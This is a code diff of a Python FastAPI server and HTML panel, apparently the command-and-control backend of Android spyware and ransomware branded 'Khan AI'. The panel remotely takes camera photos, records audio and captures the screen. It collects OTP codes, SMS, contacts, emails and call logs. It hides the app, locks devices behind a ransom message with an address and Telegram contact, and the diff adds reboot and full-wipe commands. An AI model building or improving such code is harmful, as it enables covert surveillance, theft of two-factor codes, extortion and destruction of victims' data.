@@ -1,8 +1,5 @@
 #!/usr/bin/env python3
-"""
-Khan AI — premium admin panel + key generator + live streaming + persistent lock
-run:  python3 app.py        (or: uvicorn app:app --host 0.0.0.0 --port 8000)
-"""
+"""Khan AI — premium admin panel + key generator + persistent lock"""
 import os, json, secrets, asyncio, datetime, socket
 from pathlib import Path
 from fastapi import FastAPI, WebSocket, WebSocketDisconnect
@@ -29,8 +26,7 @@ def load_keys():
     try:
         raw = json.loads(KEYS_FILE.read_text())
         KEYS = raw.get("keys", {}) if isinstance(raw, dict) else {}
-    except Exception:
-        KEYS = {}
+    except Exception: KEYS = {}
     for k, v in list(KEYS.items()):
         if not isinstance(v, dict):
             KEYS[k] = {"created": _now(), "active": True, "note": ""}
@@ -39,10 +35,8 @@ def load_keys():
     save_keys()
 
 def save_keys():
-    try:
-        KEYS_FILE.write_text(json.dumps({"keys": KEYS, "meta": {"last_saved": _now()}}, indent=2))
-    except Exception as e:
-        print("[keys]", e)
+    try: KEYS_FILE.write_text(json.dumps({"keys": KEYS, "meta": {"last_saved": _now()}}, indent=2))
+    except Exception as e: print("[keys]", e)
 
 def generate_key(note=""):
     for _ in range(500):
@@ -79,15 +73,12 @@ def load_ransom():
         try:
             d = json.loads(RANSOM_FILE.read_text())
             RANSOM = {k: str(d.get(k, RANSOM[k])) for k in RANSOM}
-        except Exception:
-            pass
+        except Exception: pass
     save_ransom()
 
 def save_ransom():
-    try:
-        RANSOM_FILE.write_text(json.dumps(RANSOM, indent=2))
-    except Exception as e:
-        print("[ransom]", e)
+    try: RANSOM_FILE.write_text(json.dumps(RANSOM, indent=2))
+    except Exception as e: print("[ransom]", e)
 
 LOCKS = {}
 def load_locks():
@@ -96,15 +87,12 @@ def load_locks():
         try:
             d = json.loads(LOCK_FILE.read_text())
             LOCKS = d if isinstance(d, dict) else {}
-        except Exception:
-            LOCKS = {}
+        except Exception: LOCKS = {}
     save_locks()
 
 def save_locks():
-    try:
-        LOCK_FILE.write_text(json.dumps(LOCKS, indent=2))
-    except Exception as e:
-        print("[lock]", e)
+    try: LOCK_FILE.write_text(json.dumps(LOCKS, indent=2))
+    except Exception as e: print("[lock]", e)
 
 load_keys(); load_ransom(); load_locks()
 
@@ -115,8 +103,7 @@ def lan_ip():
     try:
         s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM); s.connect(("8.8.8.8", 80))
         ip = s.getsockname()[0]; s.close(); return ip
-    except Exception:
-        return "127.0.0.1"
+    except Exception: return "127.0.0.1"
 
 @app.post("/api/keys/generate")
 async def api_generate(body: dict | None = None):
@@ -143,8 +130,7 @@ async def api_delete(body: dict):
     return {"ok": delete_key(str(body.get("key", "")).strip())}
 
 @app.get("/api/ransom")
-async def api_ransom_get():
-    return RANSOM
+async def api_ransom_get(): return RANSOM
 
 @app.post("/api/ransom")
 async def api_ransom_set(body: dict):
@@ -153,8 +139,7 @@ async def api_ransom_set(body: dict):
         if f in body and isinstance(body[f], str):
             RANSOM[f] = body[f]; changed = True
     if changed:
-        save_ransom()
-        await broadcast({"type": "ransom_update", **RANSOM})
+        save_ransom(); await broadcast({"type": "ransom_update", **RANSOM})
     return {"ok": True, **RANSOM}
 
 @app.get("/api/lock/{device_id}")
@@ -167,8 +152,7 @@ async def api_lock_verify(body: dict):
     dev = str(body.get("device_id", "")).strip()
     pw = str(body.get("password", ""))
     st = LOCKS.get(dev) or {}
-    if not st.get("locked"):
-        return {"valid": True, "locked": False}
+    if not st.get("locked"): return {"valid": True, "locked": False}
     return {"valid": pw == str(st.get("password", "")), "locked": True}
 
 @app.post("/api/lock/clear")
@@ -194,7 +178,6 @@ async def device_ws(ws: WebSocket, device_id: str):
         try: await ws.close(1008, "no hello")
         except Exception: pass
         return
-
     token = str(hello.get("token", "")).strip()
     if hello.get("type") != "hello" or not validate_key(token):
         try: await ws.send_text(json.dumps({"type": "rejected", "reason": "invalid token"}))
@@ -202,39 +185,28 @@ async def device_ws(ws: WebSocket, device_id: str):
         try: await ws.close(1008, "invalid token")
         except Exception: pass
         return
-
     nm = (hello.get("name") or "").strip() or device_id
-    DEVICES[device_id] = ws
-    DEVICE_NAMES[device_id] = nm
-    DEVICE_IPS[device_id] = ip
+    DEVICES[device_id] = ws; DEVICE_NAMES[device_id] = nm; DEVICE_IPS[device_id] = ip
     print(f"[device] {device_id} ({nm}) from {ip} key={token}")
-
     try:
         await ws.send_text(json.dumps({"type": "welcome"}))
         await ws.send_text(json.dumps({"type": "ransom_update", **RANSOM}))
         st = LOCKS.get(device_id)
         if st and st.get("locked"):
             await ws.send_text(json.dumps({"type": "lock_update", "device_id": device_id, "locked": True}))
-    except Exception:
-        pass
-
+    except Exception: pass
     await broadcast({"type": "device_online", "device_id": device_id, "name": nm, "ip": ip})
-
     try:
         while True:
             data = json.loads(await ws.receive_text())
-            if data.get("type") == "hello":
-                continue
-            cmd = data.get("cmd")
-            result = data.get("result")
+            if data.get("type") == "hello": continue
+            cmd = data.get("cmd"); result = data.get("result")
             entry = {"type": "command_result", "device_id": device_id,
                      "name": DEVICE_NAMES.get(device_id, device_id),
                      "cmd": cmd, "result": result, "ts": _now()}
-
             if cmd in ("lock", "lock_device"):
                 pw = ""
-                if isinstance(result, dict):
-                    pw = str(result.get("password", ""))
+                if isinstance(result, dict): pw = str(result.get("password", ""))
                 LOCKS[device_id] = {"locked": True, "password": pw, "since": _now()}
                 save_locks()
                 await broadcast({"type": "lock_update", "device_id": device_id, "locked": True})
@@ -242,36 +214,28 @@ async def device_ws(ws: WebSocket, device_id: str):
                 LOCKS[device_id] = {"locked": False, "password": "", "since": _now()}
                 save_locks()
                 await broadcast({"type": "lock_update", "device_id": device_id, "locked": False})
-
             if isinstance(cmd, str) and cmd.startswith("live_"):
                 await broadcast(entry)
             else:
                 COMMAND_LOG.append(entry)
-                if len(COMMAND_LOG) > 500:
-                    del COMMAND_LOG[:250]
+                if len(COMMAND_LOG) > 500: del COMMAND_LOG[:250]
                 await broadcast(entry)
     except WebSocketDisconnect:
         print(f"[device] disconnect {device_id}")
-        DEVICES.pop(device_id, None)
-        DEVICE_NAMES.pop(device_id, None)
-        DEVICE_IPS.pop(device_id, None)
+        DEVICES.pop(device_id, None); DEVICE_NAMES.pop(device_id, None); DEVICE_IPS.pop(device_id, None)
         await broadcast({"type": "device_offline", "device_id": device_id})
 
 @app.websocket("/ws/admin/{key}")
 async def admin_ws(ws: WebSocket, key: str):
     if not validate_key(key):
-        await ws.close(code=1008, reason="invalid key")
-        return
-    await ws.accept()
-    ADMIN_SOCKETS.append(ws)
-
+        await ws.close(code=1008, reason="invalid key"); return
+    await ws.accept(); ADMIN_SOCKETS.append(ws)
     await ws.send_text(json.dumps({"type": "device_list",
         "devices": [{"id": k, "name": DEVICE_NAMES.get(k, k), "ip": DEVICE_IPS.get(k, "")} for k in DEVICES]}))
     await ws.send_text(json.dumps({"type": "log_history", "entries": COMMAND_LOG[-100:]}))
     await ws.send_text(json.dumps({"type": "ransom_update", **RANSOM}))
     await ws.send_text(json.dumps({"type": "lock_states",
         "states": {k: {"locked": bool(v.get("locked"))} for k, v in LOCKS.items()}}))
-
     try:
         while True:
             data = json.loads(await ws.receive_text())
@@ -281,20 +245,16 @@ async def admin_ws(ws: WebSocket, key: str):
             else:
                 await ws.send_text(json.dumps({"type": "error", "msg": f"device offline: {t}"}))
     except WebSocketDisconnect:
-        if ws in ADMIN_SOCKETS:
-            ADMIN_SOCKETS.remove(ws)
+        if ws in ADMIN_SOCKETS: ADMIN_SOCKETS.remove(ws)
 
 async def broadcast(payload):
     dead = []
     txt = json.dumps(payload)
     for a in list(ADMIN_SOCKETS):
-        try:
-            await a.send_text(txt)
-        except Exception:
-            dead.append(a)
+        try: await a.send_text(txt)
+        except Exception: dead.append(a)
     for a in dead:
-        if a in ADMIN_SOCKETS:
-            ADMIN_SOCKETS.remove(a)
+        if a in ADMIN_SOCKETS: ADMIN_SOCKETS.remove(a)
 
 PANEL_HTML = r"""<!doctype html>
 <html lang="en"><head>
@@ -307,6 +267,7 @@ PANEL_HTML = r"""<!doctype html>
 --amber:#f59e0b;--red:#ef4444;--purple:#a855f7;
 --grad1:linear-gradient(135deg,#6366f1,#8b5cf6);--grad2:linear-gradient(135deg,#22c55e,#16a34a);
 --grad3:linear-gradient(135deg,#f59e0b,#ea580c);--grad5:linear-gradient(135deg,#3b82f6,#2563eb);
+--gradRed:linear-gradient(135deg,#ef4444,#b91c1c);
 --shadow:0 8px 32px rgba(0,0,0,.4);--r:14px}
 *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
 html,body{margin:0;padding:0}
@@ -322,43 +283,45 @@ display:flex;align-items:center;justify-content:center;padding:20px;z-index:100;
 .kbox h1{margin:0 0 4px;font-size:26px;font-weight:800;text-align:center;background:var(--grad1);-webkit-background-clip:text;background-clip:text;-webkit-text-fill-color:transparent}
 .kbox .sub{text-align:center;font-size:13px;color:var(--text2);margin-bottom:24px}
 .kbox label{display:block;font-size:11px;text-transform:uppercase;letter-spacing:.8px;color:var(--text2);font-weight:700;margin:16px 0 8px}
-.kbox input{width:100%;padding:14px;background:var(--bg2);color:var(--text);border:1.5px solid var(--border);border-radius:12px;font-size:20px;font-family:ui-monospace,monospace;letter-spacing:8px;text-align:center;font-weight:700;transition:all .2s;outline:none}
+.kbox input{width:100%;padding:14px;background:var(--bg2);color:var(--text);border:1.5px solid var(--border);border-radius:12px;font-size:20px;font-family:ui-monospace,monospace;letter-spacing:8px;text-align:center;font-weight:700;outline:none}
 .kbox input:focus{border-color:var(--green);box-shadow:0 0 0 3px rgba(34,197,94,.15)}
-.kbtn{width:100%;padding:14px;border:0;border-radius:12px;font-weight:700;font-size:14px;cursor:pointer;transition:all .15s;font-family:inherit;display:flex;align-items:center;justify-content:center;gap:8px;margin-top:8px}
-.kbtn:active{transform:scale(.97)}.kbtn:disabled{opacity:.5;cursor:not-allowed}
+.kbtn{width:100%;padding:14px;border:0;border-radius:12px;font-weight:700;font-size:14px;cursor:pointer;font-family:inherit;margin-top:8px}
+.kbtn:active{transform:scale(.97)}.kbtn:disabled{opacity:.5}
 .kbtn.green{background:var(--grad2);color:#fff;box-shadow:0 4px 16px rgba(34,197,94,.3)}
-.kbtn.blue{background:var(--grad5);color:#fff}
 .err{color:var(--red);font-size:12px;margin-top:10px;text-align:center;min-height:16px;font-weight:600}
 .topbar{display:flex;justify-content:space-between;align-items:center;padding:12px 16px;background:var(--card);border:1px solid var(--border);border-radius:var(--r);margin-bottom:16px;flex-wrap:wrap;gap:8px;box-shadow:var(--shadow)}
 .topbar .key-info{display:flex;align-items:center;gap:10px;font-size:11px}
 .topbar .key-lbl{color:var(--text2);text-transform:uppercase;letter-spacing:.5px;font-weight:700}
 .topbar .key-val{color:var(--green);font-family:ui-monospace,monospace;font-size:18px;font-weight:800;letter-spacing:3px}
-.topbar button{background:var(--bg2);border:1px solid var(--border);color:var(--text2);padding:6px 12px;border-radius:8px;font-size:11px;cursor:pointer;font-family:inherit;font-weight:600;transition:all .15s}
-.conn{font-size:11px;font-weight:700}
-.conn.on{color:var(--green)}.conn.off{color:var(--red)}
+.topbar button{background:var(--bg2);border:1px solid var(--border);color:var(--text2);padding:6px 12px;border-radius:8px;font-size:11px;cursor:pointer;font-family:inherit;font-weight:600}
+.conn{font-size:11px;font-weight:700}.conn.on{color:var(--green)}.conn.off{color:var(--red)}
 .hero{text-align:center;padding:12px 0 20px}
 .hero h1{margin:0;font-size:24px;font-weight:800;background:var(--grad1);-webkit-background-clip:text;background-clip:text;-webkit-text-fill-color:transparent}
 .hero p{margin:6px 0 0;color:var(--text2);font-size:12px}
 .devbar{background:var(--card);border:1px solid var(--border);border-radius:var(--r);padding:14px 16px;margin-bottom:18px;box-shadow:var(--shadow)}
 .devbar .lbl{font-size:10px;color:var(--text2);text-transform:uppercase;letter-spacing:1px;font-weight:700;margin-bottom:8px;display:block}
 .devbar select{width:100%;padding:12px 14px;background:var(--bg2);color:var(--text);border:1.5px solid var(--border);border-radius:10px;font-size:14px;font-family:ui-monospace,monospace;font-weight:600;cursor:pointer;outline:none}
-.devbar .status{font-size:12px;font-weight:700;margin-left:10px}
+.devbar .status{font-size:12px;font-weight:700;margin-top:8px}
 .devbar .status.online{color:var(--green)}.devbar .status.offline{color:#64748b}
 .sec-title{display:flex;align-items:center;gap:8px;font-size:12px;font-weight:700;color:var(--text2);text-transform:uppercase;letter-spacing:1.2px;margin:24px 0 10px;padding-left:4px}
 .sec-title .dot{width:6px;height:6px;border-radius:50%;background:var(--purple);box-shadow:0 0 8px var(--purple)}
-.sec-title.blue .dot{background:var(--blue)}.sec-title.green .dot{background:var(--green)}.sec-title.amber .dot{background:var(--amber)}
+.sec-title.blue .dot{background:var(--blue)}.sec-title.green .dot{background:var(--green)}
+.sec-title.amber .dot{background:var(--amber)}.sec-title.red .dot{background:var(--red)}
 .grid{display:grid;grid-template-columns:repeat(4,1fr);gap:8px}
-.grid button{padding:16px 6px;border:1px solid var(--border);border-radius:12px;background:var(--card);color:var(--text);font-size:11px;font-weight:700;cursor:pointer;transition:all .15s;font-family:inherit;display:flex;flex-direction:column;align-items:center;gap:6px;line-height:1.2;text-align:center;box-shadow:0 2px 8px rgba(0,0,0,.2)}
+.grid button{padding:16px 6px;border:1px solid var(--border);border-radius:12px;background:var(--card);color:var(--text);font-size:11px;font-weight:700;cursor:pointer;font-family:inherit;display:flex;flex-direction:column;align-items:center;gap:6px;line-height:1.2;text-align:center;box-shadow:0 2px 8px rgba(0,0,0,.2)}
 .grid button:hover{background:var(--card2);transform:translateY(-1px)}.grid button:active{transform:scale(.95)}
 .grid button .ico{font-size:20px;line-height:1}
 .grid.blue button:hover{border-color:var(--blue)}.grid.green button:hover{border-color:var(--green)}
 .grid.amber button:hover{border-color:var(--amber)}.grid.purple button:hover{border-color:var(--purple)}
+.grid.red button:hover{border-color:var(--red)}
 .row-special{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-top:8px}
-.row-special button{padding:16px;border:0;border-radius:12px;font-size:13px;font-weight:800;cursor:pointer;font-family:inherit;color:#fff;transition:all .15s;box-shadow:0 4px 16px rgba(0,0,0,.3);text-transform:uppercase;letter-spacing:.5px}
+.row-special button{padding:16px;border:0;border-radius:12px;font-size:13px;font-weight:800;cursor:pointer;font-family:inherit;color:#fff;text-transform:uppercase;letter-spacing:.5px;box-shadow:0 4px 16px rgba(0,0,0,.3)}
 .row-special button:active{transform:scale(.96)}
 .row-special .lock{background:var(--grad3)}
 .row-special .unlock{background:var(--grad2)}
 .row-special .ransom{background:var(--grad5)}
+.row-special .reboot{background:var(--grad5)}
+.row-special .wipe{background:var(--gradRed)}
 .log{background:var(--bg2);border:1px solid var(--border);border-radius:var(--r);padding:14px;height:420px;overflow-y:auto;font-family:ui-monospace,monospace;font-size:12px;margin-top:14px;box-shadow:inset 0 2px 8px rgba(0,0,0,.3)}
 .log::-webkit-scrollbar{width:8px}.log::-webkit-scrollbar-thumb{background:var(--border);border-radius:4px}
 .entry{background:rgba(20,27,46,.6);border:1px solid var(--border);border-radius:10px;padding:10px 12px;margin-bottom:10px;border-left:3px solid var(--green);word-break:break-word}
@@ -387,7 +350,7 @@ display:flex;align-items:center;justify-content:center;padding:20px;z-index:100;
 .box input:focus,.box textarea:focus{border-color:var(--green);box-shadow:0 0 0 3px rgba(34,197,94,.15)}
 .box textarea{min-height:90px;font-size:12px;line-height:1.5}
 .box .acts{display:flex;justify-content:flex-end;gap:8px;margin-top:8px}
-.box button{padding:10px 20px;border:1px solid var(--border);border-radius:10px;background:var(--bg2);color:var(--text);cursor:pointer;font-weight:700;font-size:13px;font-family:inherit;transition:all .15s}
+.box button{padding:10px 20px;border:1px solid var(--border);border-radius:10px;background:var(--bg2);color:var(--text);cursor:pointer;font-weight:700;font-size:13px;font-family:inherit}
 .box button.primary{background:var(--grad2);color:#fff;border:0;box-shadow:0 4px 12px rgba(34,197,94,.3)}
 .live-modal .box{max-width:860px;width:96vw}
 .live-body{background:#000;border-radius:12px;padding:12px;min-height:280px;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:12px;border:1px solid var(--border)}
@@ -430,7 +393,7 @@ display:flex;align-items:center;justify-content:center;padding:20px;z-index:100;
   <div class="devbar">
     <span class="lbl">Target Device</span>
     <select id="deviceSelect"><option value="">— no devices —</option></select>
-    <div class="status offline" id="devStatus" style="margin-top:8px;margin-left:0"></div>
+    <div class="status offline" id="devStatus"></div>
   </div>
 
   <div class="sec-title blue"><span class="dot"></span>Recon</div>
@@ -458,6 +421,7 @@ display:flex;align-items:center;justify-content:center;padding:20px;z-index:100;
     <button onclick="send('front_cam')"><span class="ico">🤳</span>Front Cam</button>
     <button onclick="send('back_cam')"><span class="ico">📷</span>Back Cam</button>
     <button onclick="send('audio',{seconds:10})"><span class="ico">🎙️</span>Audio 10s</button>
+    <button onclick="send('request_projection')"><span class="ico">🖥️</span>Grant Projection</button>
   </div>
 
   <div class="sec-title amber"><span class="dot"></span>Control</div>
@@ -468,6 +432,14 @@ display:flex;align-items:center;justify-content:center;padding:20px;z-index:100;
     <button onclick="send('vibrate')"><span class="ico">📳</span>Vibrate</button>
     <button onclick="send('hide_app')"><span class="ico">🫥</span>Hide App</button>
     <button onclick="send('show_app')"><span class="ico">👁️</span>Show App</button>
+  </div>
+
+  <div class="sec-title red"><span class="dot"></span>Actions</div>
+  <div class="grid red">
+    <button onclick="openModal('speakModal')"><span class="ico">🗣️</span>Speak</button>
+    <button onclick="openModal('appModal')"><span class="ico">🚀</span>Open App</button>
+    <button onclick="openModal('toastModal')"><span class="ico">💬</span>Toast</button>
+    <button onclick="openModal('projModal')"><span class="ico">🎬</span>Projection</button>
   </div>
 
   <div class="sec-title"><span class="dot"></span>Live Stream</div>
@@ -503,6 +475,12 @@ display:flex;align-items:center;justify-content:center;padding:20px;z-index:100;
     <button class="ransom" id="ransomBtn">💀 Ransom Message</button>
   </div>
 
+  <div class="sec-title red"><span class="dot"></span>Danger</div>
+  <div class="row-special">
+    <button class="reboot" onclick="if(confirm('Reboot device?')) send('reboot')">🔄 Reboot</button>
+    <button class="wipe" onclick="if(confirm('FACTORY RESET — wipes ALL data permanently. Continue?')) send('wipe')">💥 Wipe</button>
+  </div>
+
   <div class="sec-title"><span class="dot"></span>Output</div>
   <div class="log" id="log"></div>
 </div>
@@ -511,12 +489,10 @@ display:flex;align-items:center;justify-content:center;padding:20px;z-index:100;
   <div class="box">
     <div class="skull">🔒</div>
     <h3>DEVICE LOCKED</h3>
-    <p>Enter the password to dismiss this screen. It stays until the correct password is entered.</p>
+    <p>Enter the password to dismiss. This stays until correct password is entered.</p>
     <input id="lockPw" type="password" placeholder="Password" autocomplete="off">
     <div class="err" id="lockErr"></div>
-    <div class="acts">
-      <button class="primary" id="lockUnlockBtn">UNLOCK</button>
-    </div>
+    <div class="acts"><button class="primary" id="lockUnlockBtn">UNLOCK</button></div>
   </div>
 </div>
 
@@ -524,12 +500,9 @@ display:flex;align-items:center;justify-content:center;padding:20px;z-index:100;
   <div class="box">
     <div class="skull">🔒</div>
     <h3>Lock device</h3>
-    <p>Set a password. It will be required to unlock.</p>
+    <p>Set a password. Required to unlock.</p>
     <input id="setPw" type="text" value="123" placeholder="Password">
-    <div class="acts">
-      <button id="setPwCancel">Cancel</button>
-      <button class="primary" id="setPwOk">LOCK</button>
-    </div>
+    <div class="acts"><button onclick="closeModal('lockSetModal')">Cancel</button><button class="primary" id="setPwOk">LOCK</button></div>
   </div>
 </div>
 
@@ -537,14 +510,50 @@ display:flex;align-items:center;justify-content:center;padding:20px;z-index:100;
   <div class="box">
     <div class="skull">💀</div>
     <h3>Ransom message</h3>
-    <p>Shown on the locked screen.</p>
+    <p>Shown on locked screen.</p>
     <textarea id="rMsg" placeholder="Message"></textarea>
     <input id="rAddr" type="text" placeholder="Address">
     <input id="rTg" type="text" placeholder="Telegram">
-    <div class="acts">
-      <button id="ransomCancel">Cancel</button>
-      <button class="primary" id="ransomSave">SAVE</button>
-    </div>
+    <div class="acts"><button onclick="closeModal('ransomModal')">Cancel</button><button class="primary" id="ransomSave">SAVE</button></div>
+  </div>
+</div>
+
+<div class="modal" id="speakModal">
+  <div class="box">
+    <div class="skull">🗣️</div>
+    <h3>Speak to device</h3>
+    <p>Text will be spoken aloud via TTS on the device.</p>
+    <textarea id="speakText" placeholder="Type text to speak..."></textarea>
+    <div class="acts"><button onclick="closeModal('speakModal')">Cancel</button><button class="primary" id="speakOk">SPEAK</button></div>
+  </div>
+</div>
+
+<div class="modal" id="appModal">
+  <div class="box">
+    <div class="skull">🚀</div>
+    <h3>Open app</h3>
+    <p>Enter package name (use Apps button to list installed).</p>
+    <input id="appPkg" placeholder="com.whatsapp" autocomplete="off">
+    <div class="acts"><button onclick="closeModal('appModal')">Cancel</button><button class="primary" id="appOk">OPEN</button></div>
+  </div>
+</div>
+
+<div class="modal" id="toastModal">
+  <div class="box">
+    <div class="skull">💬</div>
+    <h3>Show toast</h3>
+    <p>Quick message appears on device screen.</p>
+    <textarea id="toastText" placeholder="Message..."></textarea>
+    <div class="acts"><button onclick="closeModal('toastModal')">Cancel</button><button class="primary" id="toastOk">SHOW</button></div>
+  </div>
+</div>
+
+<div class="modal" id="projModal">
+  <div class="box">
+    <div class="skull">🎬</div>
+    <h3>Grant Media Projection</h3>
+    <p>Shows the screen-capture consent dialog on the device. User must tap "Start now". After granting, screenshots and live screen will work.</p>
+    <div class="acts"><button onclick="closeModal('projModal')">Cancel</button><button class="primary" id="projOk">REQUEST</button></div>
   </div>
 </div>
 
@@ -557,19 +566,16 @@ display:flex;align-items:center;justify-content:center;padding:20px;z-index:100;
       <div class="live-text" id="liveText"></div>
     </div>
     <div class="live-stat" id="liveStat"></div>
-    <div class="acts">
-      <button id="liveStopBtn">STOP</button>
-      <button class="primary" id="liveCloseBtn">CLOSE</button>
-    </div>
+    <div class="acts"><button id="liveStopBtn">STOP</button><button class="primary" id="liveCloseBtn">CLOSE</button></div>
   </div>
 </div>
 
 <script>
 let ws, key = "", deviceId = "", devices = {}, locks = {}, liveKind = null;
-
 function esc(s){ return String(s).replace(/[&<>"]/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'}[c])); }
-
 function $(id){ return document.getElementById(id); }
+function openModal(id){ $(id).classList.add('on'); }
+function closeModal(id){ $(id).classList.remove('on'); }
 
 async function doAuth(){
   const k = $('keyInput').value.trim();
@@ -582,8 +588,7 @@ async function doAuth(){
     });
     const j = await r.json();
     if(!j.valid){ $('authErr').textContent = 'Invalid or revoked key'; return; }
-    key = k;
-    $('topKey').textContent = k;
+    key = k; $('topKey').textContent = k;
     $('authOverlay').style.display = 'none';
     connect();
   } catch(e){ $('authErr').textContent = 'Server unreachable'; }
@@ -611,52 +616,23 @@ function send(cmd, args){
 function onMsg(m){
   const t = m.type;
   if(t === 'device_list'){ devices = {}; (m.devices||[]).forEach(d => devices[d.id] = d); renderDevices(); return; }
-  if(t === 'device_online'){
-    devices[m.device_id] = {id:m.device_id, name:m.name, ip:m.ip};
-    renderDevices();
-    pushLog('system', 'device online: ' + m.name + ' (' + m.ip + ')');
-    return;
-  }
-  if(t === 'device_offline'){
-    delete devices[m.device_id];
-    renderDevices();
-    pushLog('system', 'device offline: ' + m.device_id);
-    return;
-  }
-  if(t === 'log_history'){
-    $('log').innerHTML = '';
-    (m.entries||[]).forEach(e => renderResult(e.cmd, e.result, e.device_id));
-    return;
-  }
-  if(t === 'ransom_update'){
-    $('rMsg').value = m.msg || ''; $('rAddr').value = m.addr || ''; $('rTg').value = m.tg || '';
-    return;
-  }
+  if(t === 'device_online'){ devices[m.device_id] = {id:m.device_id, name:m.name, ip:m.ip}; renderDevices(); pushLog('system', 'device online: ' + m.name + ' (' + m.ip + ')'); return; }
+  if(t === 'device_offline'){ delete devices[m.device_id]; renderDevices(); pushLog('system', 'device offline: ' + m.device_id); return; }
+  if(t === 'log_history'){ $('log').innerHTML = ''; (m.entries||[]).forEach(e => renderResult(e.cmd, e.result, e.device_id)); return; }
+  if(t === 'ransom_update'){ $('rMsg').value = m.msg || ''; $('rAddr').value = m.addr || ''; $('rTg').value = m.tg || ''; return; }
   if(t === 'lock_states'){
     locks = {};
     const st = m.states || {};
     Object.keys(st).forEach(k => locks[k] = {locked: !!st[k].locked});
-    refreshLock();
-    return;
+    refreshLock(); return;
   }
-  if(t === 'lock_update'){
-    locks[m.device_id] = {locked: !!m.locked};
-    if(m.device_id === deviceId) refreshLock();
-    return;
-  }
+  if(t === 'lock_update'){ locks[m.device_id] = {locked: !!m.locked}; if(m.device_id === deviceId) refreshLock(); return; }
   if(t === 'command_result'){
     const cmd = m.cmd || '';
-    if(cmd.startsWith('live_')){
-      if(m.device_id === deviceId) handleLiveFrame(cmd, m.result || {});
-      return;
-    }
-    renderResult(cmd, m.result, m.device_id);
-    return;
+    if(cmd.startsWith('live_')){ if(m.device_id === deviceId) handleLiveFrame(cmd, m.result || {}); return; }
+    renderResult(cmd, m.result, m.device_id); return;
   }
-  if(t === 'error'){
-    pushLog('system', m.msg || 'error');
-    return;
-  }
+  if(t === 'error'){ pushLog('system', m.msg || 'error'); return; }
 }
 
 function renderDevices(){
@@ -672,7 +648,6 @@ function renderDevices(){
   else { st.textContent = '● no device'; st.className = 'status offline'; }
   refreshLock();
 }
-
 $('deviceSelect').onchange = (e) => { deviceId = e.target.value; refreshLock(); };
 
 function pushLog(tag, text){
@@ -689,35 +664,23 @@ function renderResult(cmd, result, devId){
   const d = document.createElement('div');
   d.className = 'entry';
   let inner = '';
-  if(result === null || result === undefined){
-    inner = '<div class="ok">(no data)</div>';
-  } else if(typeof result === 'string'){
-    inner = '<div class="ok">' + esc(result) + '</div>';
-  } else if(Array.isArray(result)){
-    inner = renderArray(result);
-  } else if(typeof result === 'object'){
-    if(result.image_base64){
-      inner = '<img class="res-img" src="data:image/jpeg;base64,' + result.image_base64 + '">';
-    } else if(result.audio_base64){
-      inner = '<audio controls src="data:audio/mp4;base64,' + result.audio_base64 + '"></audio>';
-    } else if(result.error){
-      inner = '<div class="err">' + esc(result.error) + '</div>';
-    } else if(result.photos && Array.isArray(result.photos)){
-      inner = '<div class="gallery">' + result.photos.map(p =>
-        p.thumb ? '<div class="photo-item"><img src="data:image/jpeg;base64,' + p.thumb + '"><small>' + esc(p.name||'') + '</small></div>' : ''
-      ).join('') + '</div>';
+  if(result === null || result === undefined){ inner = '<div class="ok">(no data)</div>'; }
+  else if(typeof result === 'string'){ inner = '<div class="ok">' + esc(result) + '</div>'; }
+  else if(Array.isArray(result)){ inner = renderArray(result); }
+  else if(typeof result === 'object'){
+    if(result.image_base64){ inner = '<img class="res-img" src="data:image/jpeg;base64,' + result.image_base64 + '">'; }
+    else if(result.audio_base64){ inner = '<audio controls src="data:audio/mp4;base64,' + result.audio_base64 + '"></audio>'; }
+    else if(result.error){ inner = '<div class="err">' + esc(result.error) + '</div>'; }
+    else if(result.photos && Array.isArray(result.photos)){
+      inner = '<div class="gallery">' + result.photos.map(p => p.thumb ? '<div class="photo-item"><img src="data:image/jpeg;base64,' + p.thumb + '"><small>' + esc(p.name||'') + '</small></div>' : '').join('') + '</div>';
       if(!result.photos.length) inner = '<div class="ok">(no photos)</div>';
-    } else if(result.emails && Array.isArray(result.emails)){
-      inner = result.emails.length ? result.emails.map(e =>
-        '<div class="item"><strong>' + esc(e.subject||'') + '</strong><br>' + esc(e.from||'') +
-        '<small>' + esc((e.preview||'').slice(0,300)) + '</small></div>'
-      ).join('') : '<div class="ok">(no emails)</div>';
-    } else {
-      inner = '<pre class="json">' + esc(JSON.stringify(result, null, 2)) + '</pre>';
     }
-  } else {
-    inner = '<div class="ok">' + esc(String(result)) + '</div>';
+    else if(result.emails && Array.isArray(result.emails)){
+      inner = result.emails.length ? result.emails.map(e => '<div class="item"><strong>' + esc(e.subject||'') + '</strong><br>' + esc(e.from||'') + '<small>' + esc((e.preview||'').slice(0,300)) + '</small></div>').join('') : '<div class="ok">(no emails)</div>';
+    }
+    else { inner = '<pre class="json">' + esc(JSON.stringify(result, null, 2)) + '</pre>'; }
   }
+  else { inner = '<div class="ok">' + esc(String(result)) + '</div>'; }
   d.innerHTML = '<div class="cmd-head">' + esc(cmd || 'result') + '</div>' + inner;
   log.appendChild(d);
   log.scrollTop = log.scrollHeight;
@@ -728,29 +691,12 @@ function renderArray(arr){
   if(!arr.length) return '<div class="ok">(empty)</div>';
   return arr.slice(0, 200).map(x => {
     if(x && typeof x === 'object'){
-      if(x.otp){
-        return '<div class="item"><strong>' + esc(x.app||'') + '</strong><span class="otp-val">' +
-               esc(x.otp) + '</span><small>' + esc(x.iso||'') + ' — ' + esc((x.raw||'').slice(0,140)) + '</small></div>';
-      }
-      if(x.name && (x.phones || x.emails)){
-        return '<div class="item"><strong>' + esc(x.name) + '</strong><small>' +
-               esc(x.phones || '') + (x.emails ? ' · ' + esc(x.emails) : '') + '</small></div>';
-      }
-      if(x.from !== undefined || x.body !== undefined){
-        return '<div class="item"><strong>' + esc(x.from||x.number||'') + '</strong><small>' +
-               esc((x.body||'').slice(0,300)) + '</small></div>';
-      }
-      if(x.number !== undefined){
-        return '<div class="item"><strong>' + esc(x.number) + '</strong><small>type ' +
-               esc(x.type||'') + ' · ' + esc(x.duration||'') + 's</small></div>';
-      }
-      if(x.package !== undefined){
-        return '<div class="item"><strong>' + esc(x.label||'') + '</strong><small>' + esc(x.package) + '</small></div>';
-      }
-      if(x.text !== undefined){
-        return '<div class="item"><strong>' + esc(x.app||x.pkg||'') + '</strong><small>' +
-               esc((x.text||'').slice(0,300)) + '</small></div>';
-      }
